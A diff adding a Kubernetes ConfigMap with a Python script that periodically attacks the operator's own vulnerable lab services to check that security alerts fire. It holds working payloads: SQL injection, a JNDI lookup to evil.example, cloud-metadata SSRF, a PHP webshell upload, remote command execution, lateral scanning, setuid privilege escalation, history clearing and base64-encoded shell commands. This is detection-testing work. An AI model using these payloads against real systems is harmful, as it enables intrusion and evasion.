@@ -1,0 +1,182 @@
+# attack-runner 가 3시간마다 도는 공격 스크립트. 설계: langGraph docs/runtime-anomaly-judgement-design.md 3-1.
+# 공격은 kubectl exec 가 아니라 네트워크로 한다 → 웹 서버가 셸을 띄우는 실제 원격 실행 모양이 Tetragon 에 남는다.
+# 실행마다 시나리오 하나(차례로 돈다) + 조용한 공격(지금 규칙으로는 기록만 되는 것)을 돌고, 결과를 JSON 한 줄씩 남긴다.
+apiVersion: v1
+kind: ConfigMap
+metadata:
+  name: attack-runner
+  namespace: demo
+data:
+  runner.py: |
+    import json, os, shlex, ssl, time, urllib.error, urllib.parse, urllib.request
+    from datetime import datetime, timedelta, timezone
+
+    PHP = "http://attack-lab-php.demo.svc"
+    JAVA = "http://attack-lab-java.demo.svc:8080"
+    PY = "http://attack-lab-python.demo.svc:8080"
+    GATEWAY, HOST = "http://192.168.123.201", "demo.ascode.click"  # public-gateway → WAF → demo-app
+    LOADGEN = "http://load-gen.demo.svc:9101"
+    KEEP = timedelta(hours=float(os.getenv("KEEP_QUARANTINED_HOURS", "3")))
+
+
+    def log(**kv):
+        print(json.dumps({"at": datetime.now(timezone.utc).isoformat(timespec="seconds"), **kv}, ensure_ascii=False), flush=True)
+
+
+    def call(url, data=None, headers=None, method=None, timeout=8):
+        req = urllib.request.Request(url, data=data, headers=headers or {}, method=method)
+        try:
+            with urllib.request.urlopen(req, timeout=timeout) as r:
+                return r.status, r.read(2000).decode("utf-8", "replace")
+        except urllib.error.HTTPError as e:
+            return e.code, ""
+        except Exception as e:  # 막혀서 연결이 끊기거나 응답이 없다 = 차단됐을 수 있다
+            return 0, type(e).__name__
+
+
+    def rce(base, cmd, path="/run?c="):
+        return call(base + path + urllib.parse.quote(cmd), timeout=12)
+
+
+    def gw(path, ip, ua="Mozilla/5.0"):
+        return call(GATEWAY + path, headers={"Host": HOST, "CF-Connecting-IP": ip, "User-Agent": ua})[0]
+
+
+    # ── 시나리오: (이름, 기대 알림, 함수 → 결과 dict) ──
+
+    def s_waf():
+        attacks = ["/api/orders/1?id=1%27%20OR%20%271%27=%271", "/api/orders?q=%3Cscript%3Ealert(1)%3C/script%3E",
+                   "/api/orders?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd", "/api/orders?cmd=;cat%20/etc/passwd",
+                   "/api/orders?x=%24%7Bjndi:ldap://evil.example/a%7D", "/api/orders?file=php://filter/resource=index",
+                   "/.env", "/api/orders?u=http://169.254.169.254/latest/meta-data/"]
+        codes = [gw(a, "198.51.100.31") for a in attacks] + [gw("/api/orders/1", "198.51.100.31", ua) for ua in ("sqlmap/1.8", "Nikto")]
+        return {"blocked": codes.count(403), "sent": len(codes), "normal": gw("/api/orders/1", "198.51.100.32")}
+
+
+    def s_webshell():
+        out = []
+        for _ in range(3):  # 5분 안에 세 번 → DemoWebshellRepeated → 격리
+            out.append(rce(JAVA, "id")[1][:20])
+            out.append(rce(PHP, "id", "/cmd.php?c=")[1][:20])
+            time.sleep(20)
+        return {"ran": sum("uid=" in o for o in out), "tries": len(out)}
+
+
+    def s_tamper():
+        a = call(PHP + "/upload.php?p=/var/www/html/uploads/s.php", data=b"<?php system($_GET[0]);", method="POST")
+        b = call(PHP + "/upload.php?p=/tmp/note.txt", data=b"ok", method="POST")
+        return {"webroot": a[1][:60], "tmp": b[1][:60]}
+
+
+    def s_rate():
+        codes = [gw(f"/api/orders/{i}", "198.51.100.41") for i in range(400)]
+        return {"429": codes.count(429), "sent": len(codes), "other_ip": gw("/api/orders/1", "198.51.100.42")}
+
+
+    def s_dropper():
+        with open("/usr/bin/id", "rb") as f:
+            body = f.read()
+        up = call(PHP + "/upload.php?p=/tmp/x&x=1", data=body, method="POST")
+        run = call(PHP + "/run.php?b=/tmp/x")
+        return {"upload": up[1][:40], "ran": "uid=" in run[1]}
+
+
+    # attack-lab-python 은 명령을 10초에 끊는다 → 둘로 나눈다 (막힌 연결은 시간 초과까지 기다린다)
+    _NET = ("import socket, urllib.request as u\n"
+            "def h(x):\n"
+            "  try: return u.urlopen(x, timeout=2).status\n"
+            "  except Exception as e: return type(e).__name__\n"
+            "def t(a, p, s=2):\n"
+            "  try: socket.create_connection((a, p), s).close(); return 1\n"
+            "  except Exception: return 0\n")
+    LATERAL = _NET + "print('lateral', h('http://n8n.aiops.svc:5678/healthz'), h('http://keycloak.keycloak.svc/'), 'egress', t('1.1.1.1', 443), t('8.8.8.8', 53))\n"
+    SCAN = _NET + ("try: ip = socket.gethostbyname('keycloak.keycloak.svc')\n"
+                   "except Exception: ip = '10.96.0.1'\n"
+                   "print('scan_open', sum(t(ip, p, 0.2) for p in range(1, 41)))\n")
+
+
+    def s_flow():
+        return {"lateral": rce(PY, "python3 -c " + shlex.quote(LATERAL))[1][:120], "scan": rce(PY, "python3 -c " + shlex.quote(SCAN))[1][:60]}
+
+
+    def s_privesc():
+        out = rce(PY, "cp /bin/ls /tmp/y; chmod 4755 /tmp/y; echo chmod=$?; ls -l /tmp/y | cut -c1-10; su -s /bin/sh nobody -c id; echo su=$?")[1]
+        return {"out": out[:160]}
+
+
+    def s_traffic():
+        call(LOADGEN + "/chaos/drop?factor=0.05", method="POST")
+        try:
+            time.sleep(600)
+        finally:
+            call(LOADGEN + "/chaos/reset", method="POST")
+        return {"dropped_seconds": 600}
+
+
+    SCENARIOS = [
+        ("waf", "DemoWafAttackBlocked", s_waf),
+        ("webshell", "DemoWebshellBlocked, DemoWebshellRepeated", s_webshell),
+        ("tamper", "DemoFileTamperBlocked", s_tamper),
+        ("rate", "DemoRateLimited", s_rate),
+        ("dropper", "DemoCompromiseBlocked", s_dropper),
+        ("flow", "DemoFlowPolicyDenied, DemoPortScan", s_flow),
+        ("privesc", "DemoCompromiseBlocked", s_privesc),
+        ("traffic", "이상 탐지 모델 (요청 급감)", s_traffic),
+    ]
+
+    # 조용한 공격: 원격 실행 뒤 흔히 하는 일. 지금 규칙에는 걸리지 않고 기록만 된다 → 런타임 이상 판단(P1~P3)이 잡아야 한다.
+    QUIET = [
+        ("discovery", "id; uname -a; head -3 /etc/passwd; env | cut -d= -f1 | head -20; ls /var/run/secrets 2>&1 | head -2"),
+        ("kill", "sleep 300 & p=$!; kill -9 $p; echo killed=$p"),
+        ("delete", "echo x > /tmp/q.txt; rm -f /tmp/q.txt; echo deleted"),
+        ("history", "unset HISTFILE; history -c 2>/dev/null; echo cleared"),
+        ("encoded", "echo aWQ7IHVuYW1lIC1yCg== | base64 -d | sh"),
+    ]
+
+
+    def cleanup():
+        """격리된 attack-lab 파드를 KEEP 이 지나면 지운다 (KubeScope 에 기록은 남는다). 다른 격리 파드는 건드리지 않는다."""
+        sa = "/var/run/secrets/kubernetes.io/serviceaccount"
+        token = open(f"{sa}/token").read()
+        ctx = ssl.create_default_context(cafile=f"{sa}/ca.crt")
+        api = "https://kubernetes.default.svc/api/v1/namespaces/demo/pods"
+        hdr = {"Authorization": f"Bearer {token}"}
+        req = urllib.request.Request(api + "?labelSelector=" + urllib.parse.quote("security.kube-chatops/quarantine=true"), headers=hdr)
+        with urllib.request.urlopen(req, context=ctx, timeout=10) as r:
+            pods = json.load(r)["items"]
+        now = datetime.now(timezone.utc)
+        for p in pods:
+            ann = p["metadata"].get("annotations", {})
+            try:
+                orig = json.loads(ann.get("security.kube-chatops/original-labels", "{}"))
+                at = datetime.fromisoformat(ann["security.kube-chatops/quarantined-at"].replace("Z", "+00:00"))
+            except (KeyError, ValueError):
+                continue
+            if orig.get("kube-chatops/purpose") != "security-test" or now - at < KEEP:
+                continue
+            name = p["metadata"]["name"]
+            d = urllib.request.Request(f"{api}/{name}", headers=hdr, method="DELETE")
+            with urllib.request.urlopen(d, context=ctx, timeout=10):
+                pass
+            log(step="cleanup", pod=name, quarantined_at=at.isoformat())
+
+
+    def main():
+        pick = os.getenv("ATTACK_SCENARIO", "auto")
+        i = int(time.time() // (3 * 3600)) % len(SCENARIOS) if pick == "auto" else [s[0] for s in SCENARIOS].index(pick)
+        try:
+            cleanup()
+        except Exception as e:
+            log(step="cleanup", error=str(e)[:200])
+        for name, cmd in QUIET:
+            st, out = rce(PY, cmd)
+            log(step="quiet", name=name, status=st, out=out[:160])
+        name, expect, fn = SCENARIOS[i]
+        log(step="scenario", name=name, expect=expect, phase="start")
+        try:
+            log(step="scenario", name=name, expect=expect, phase="done", result=fn())
+        except Exception as e:
+            log(step="scenario", name=name, expect=expect, phase="error", error=str(e)[:200])
+
+
+    main()
